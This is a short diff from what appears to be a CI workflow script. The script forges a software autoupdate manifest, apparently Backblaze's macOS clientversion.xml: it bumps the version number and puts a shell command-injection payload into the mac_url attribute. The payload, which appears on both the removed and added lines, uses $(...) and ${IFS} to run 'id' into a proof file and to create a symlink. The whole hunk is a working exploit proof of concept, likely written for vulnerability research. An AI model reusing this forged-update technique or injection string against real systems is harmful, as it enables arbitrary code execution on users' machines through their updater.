@@ -71,7 +71,7 @@ jobs:
           s = live.decode("utf-8")
           assert "<autoupdate" in s
           s2 = re.sub(r'(<autoupdate[^>]*\bmac_version=")[^"]*(")', r'\g<1>99.0.0.1\g<2>', s, count=1)
-          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x#&quot;;cd${IFS}..;id&gt;bzproof;&quot;.zip'
+          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x#$(cd${IFS}..;id&gt;bzproof;cd${IFS}bzupdates;ln${IFS}-s${IFS}*.zip${IFS}x#o.zip;echo${IFS}o).zip'
           s2 = re.sub(r'(<autoupdate[^>]*\bmac_url=")[^"]*(")', lambda m: m.group(1) + payload_attr + m.group(2), s2, count=1)
           pathlib.Path("forged-clientversion.xml").write_text(s2)
           print("changed lines:")
